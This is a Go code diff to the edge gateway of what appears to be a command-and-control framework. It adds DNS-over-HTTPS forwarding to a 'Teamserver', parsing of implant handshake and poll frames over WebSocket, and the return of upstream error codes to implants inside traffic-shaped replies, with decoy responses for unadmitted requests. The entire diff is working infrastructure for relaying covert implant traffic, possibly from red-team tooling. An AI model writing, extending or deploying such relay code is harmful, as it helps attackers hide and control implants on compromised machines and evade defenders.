@@ -8,6 +8,7 @@ import (
 	"crypto/tls"
 	"crypto/x509"
 	"crypto/x509/pkix"
+	"encoding/binary"
 	"errors"
 	"fmt"
 	"io"
@@ -399,6 +400,10 @@ func (g *Gateway) handle(w http.ResponseWriter, r *http.Request) {
 		g.respondDecoy(w, r, "decode")
 		return
 	}
+	if isDoHRequest(r) {
+		g.forwardDoH(w, r, admitted, body)
+		return
+	}
 	internalPath := internalPathForRequest(admitted.snapshot.Spec, r)
 	payload := body
 	if internalPath == "/oob/" {
@@ -457,6 +462,45 @@ func (g *Gateway) handle(w http.ResponseWriter, r *http.Request) {
 	_, _ = w.Write(respBody)
 }
 
+func isDoHRequest(r *http.Request) bool {
+	ct := strings.ToLower(strings.TrimSpace(strings.SplitN(r.Header.Get("Content-Type"), ";", 2)[0]))
+	return ct == "application/dns-message"
+}
+
+// forwardDoH passes an admitted application/dns-message request through to
+// the Teamserver DoH endpoint (/v1/doh) verbatim: the Noise envelope inside
+// the DNS wire payload stays opaque to the edge.
+func (g *Gateway) forwardDoH(w http.ResponseWriter, r *http.Request, admitted *admittedRequest, body []byte) {
+	headers := map[string]string{"Content-Type": "application/dns-message"}
+	if v := r.Header.Get("Accept"); v != "" {
+		headers["Accept"] = v
+	}
+	ctx, cancel := context.WithTimeout(r.Context(), edgeForwardTimeout)
+	resp, err := g.fwd.Forward(ctx, &pb.EdgeForwardRequest{
+		Method: http.MethodPost, Path: "/v1/doh", Headers: headers, Body: body,
+		RemoteAddr: r.RemoteAddr, TlsFingerprint: g.fpStore.get(r.RemoteAddr),
+	})
+	cancel()
+	if err != nil || resp.GetStatusCode() >= 400 {
+		g.counters.backhaulErrors.Add(1)
+		g.respondDecoy(w, r, "backhaul")
+		return
+	}
+	g.counters.admitted.Add(1)
+	for k, v := range resp.GetHeaders() {
+		if strings.EqualFold(k, "Content-Length") {
+			continue
+		}
+		w.Header().Set(k, v)
+	}
+	status := int(resp.GetStatusCode())
+	if status == 0 {
+		status = http.StatusOK
+	}
+	w.WriteHeader(status)
+	_, _ = w.Write(resp.GetBody())
+}
+
 // internalPathForRequest maps a shaped public request to the Teamserver
 // gateway path. OOB chunk transfers (/oob/...) bypass L2 decoding and are
 // forwarded verbatim after L1 admission; WebSocket upgrades target /v1/ws.
@@ -508,6 +552,39 @@ func forwardHeadersForRequest(spec shaping.Profile, r *http.Request, internalPat
 	return out
 }
 
+// extractImplantWSAction detects the Workhorse /v1/ws binary action frame
+// carried inside an L1-shaped WebSocket message:
+//
+//	0x01 + HandshakeMessage
+//	0x02 + uint16BE(len(transportID)) + transportID + SealedEnvelope
+//
+// It returns the action name and the frame body without the action prefix.
+// The transportID length prefix is kept for the backhaul handler, which
+// parses it when X-CS-WS-Action is set.
+func extractImplantWSAction(payload []byte) (string, []byte, bool) {
+	if len(payload) < 1 {
+		return "", nil, false
+	}
+	switch payload[0] {
+	case 1:
+		if len(payload) < 2 {
+			return "", nil, false
+		}
+		return "handshake", payload[1:], true
+	case 2:
+		if len(payload) < 4 {
+			return "", nil, false
+		}
+		tidLen := int(binary.BigEndian.Uint16(payload[1:3]))
+		if tidLen <= 0 || tidLen > 256 || 3+tidLen >= len(payload) {
+			return "", nil, false
+		}
+		return "poll", payload[1:], true
+	default:
+		return "", nil, false
+	}
+}
+
 func (g *Gateway) handleWebSocket(w http.ResponseWriter, r *http.Request, admitted *admittedRequest) {
 	headers, internalPath := forwardHeaders(admitted.snapshot.Spec, r.Header)
 	conn, err := g.upgrader.Upgrade(w, r, nil)
@@ -529,24 +606,59 @@ func (g *Gateway) handleWebSocket(w http.ResponseWriter, r *http.Request, admitt
 		if err != nil {
 			return
 		}
+		fwdPath := internalPath
+		fwdHeaders := headers
+		action, actionBody, actionMode := extractImplantWSAction(payload)
+		if actionMode {
+			payload = actionBody
+			fwdPath = "/v1/ws"
+			fwdHeaders = make(map[string]string, len(headers)+1)
+			for k, v := range headers {
+				fwdHeaders[k] = v
+			}
+			fwdHeaders["X-CS-WS-Action"] = action
+		}
 		ctx, cancel := context.WithTimeout(r.Context(), edgeForwardTimeout)
 		resp, err := g.fwd.Forward(ctx, &pb.EdgeForwardRequest{
-			Method: http.MethodPost, Path: internalPath, Headers: headers, Body: payload,
+			Method: http.MethodPost, Path: fwdPath, Headers: fwdHeaders, Body: payload,
 			RemoteAddr: r.RemoteAddr, TlsFingerprint: fp,
 		})
 		cancel()
 		if err != nil || resp.GetStatusCode() >= 400 {
 			g.counters.backhaulErrors.Add(1)
 			status := int32(http.StatusBadGateway)
+			errMsg := "edge backhaul error"
 			if resp != nil && resp.GetStatusCode() >= 400 {
 				status = resp.GetStatusCode()
+				errMsg = strings.TrimSpace(string(resp.GetBody()))
+				if errMsg == "" {
+					errMsg = fmt.Sprintf("edge upstream status %d", status)
+				}
 			}
-			appErr := []byte(fmt.Sprintf("edge upstream status %d", status))
-			if err := conn.WriteControl(websocket.CloseMessage,
-				websocket.FormatCloseMessage(int(status), "upstream error"), time.Now().Add(time.Second)); err != nil {
-				_ = appErr
+			if actionMode {
+				// Mirror the gateway /v1/ws error frame inside the shaped
+				// WebSocket reply so the implant can observe the real status
+				// (401/409/bad request) instead of only seeing a closed socket.
+				msgBytes := []byte(errMsg)
+				if len(msgBytes) > 2048 {
+					msgBytes = msgBytes[:2048]
+				}
+				gwErr := make([]byte, 3+len(msgBytes))
+				gwErr[0] = 1
+				binary.BigEndian.PutUint16(gwErr[1:3], uint16(status))
+				copy(gwErr[3:], msgBytes)
+				_, _, errBody, encErr := shaping.EncodeResponse(admitted.snapshot.Spec, gwErr, time.Now().UTC())
+				if encErr == nil {
+					_ = conn.SetWriteDeadline(time.Now().Add(edgeWebSocketIdleTimeout))
+					if writeErr := conn.WriteMessage(websocket.BinaryMessage, errBody); writeErr == nil && err == nil {
+						continue
+					}
+				}
+				return
 			}
 			_ = conn.SetWriteDeadline(time.Now().Add(time.Second))
+			_ = conn.WriteControl(websocket.CloseMessage,
+				websocket.FormatCloseMessage(int(status), "upstream error"), time.Now().Add(time.Second))
 			_ = conn.WriteMessage(websocket.CloseMessage,
 				websocket.FormatCloseMessage(websocket.CloseInternalServerErr, "upstream error"))
 			return
